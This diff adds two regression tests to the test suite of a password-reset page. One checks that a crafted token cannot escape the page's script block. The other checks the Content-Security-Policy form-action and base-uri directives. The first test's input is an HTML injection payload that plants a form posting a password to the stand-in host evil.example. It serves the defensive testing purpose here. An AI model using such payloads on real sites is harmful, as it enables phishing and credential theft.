@@ -19,6 +19,29 @@ describe("GET /api/auth/reset-password (self-served reset page)", () => {
     expect(res.text).toContain(`nonce="${nonceMatch[1]}"`);
   });
 
+  it("does not let a crafted token break out of the script block", async () => {
+    const attack = '</script><form action="https://evil.example"><input name="pw">';
+    const res = await request(app).get(
+      `/api/auth/reset-password?token=${encodeURIComponent(attack)}`,
+    );
+
+    expect(res.status).toBe(200);
+    expect(res.text).not.toContain("<form action=");
+    expect(res.text.match(/<\/script>/g)).toHaveLength(1);
+
+    // Escaping must not change the value the page sends back to the server.
+    const literal = res.text.match(/var TOKEN = (".*");/)[1];
+    expect(JSON.parse(literal)).toBe(attack);
+  });
+
+  it("only allows the page to submit forms to its own origin", async () => {
+    const res = await request(app).get("/api/auth/reset-password?token=abc");
+    const csp = res.headers["content-security-policy"] || "";
+
+    expect(csp).toContain("form-action 'self'");
+    expect(csp).toContain("base-uri 'none'");
+  });
+
   it("still returns the page (no crash) when the token is missing", async () => {
     const res = await request(app).get("/api/auth/reset-password");
     expect(res.status).toBe(200);
